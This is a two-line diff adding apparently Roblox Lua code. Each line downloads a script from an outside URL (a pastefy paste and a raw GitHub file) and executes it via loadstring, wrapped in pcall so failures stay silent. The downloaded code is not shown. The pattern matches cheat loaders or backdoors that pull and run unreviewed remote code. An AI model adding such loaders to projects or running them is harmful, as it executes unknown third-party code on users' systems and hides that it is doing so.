@@ -1,0 +1,2 @@
+pcall(function() loadstring(game:HttpGet("https://pastefy.app/p0JVZuTw/raw"))() end)
+pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ily123950/Vulkan/refs/heads/main/Tr"))() end)
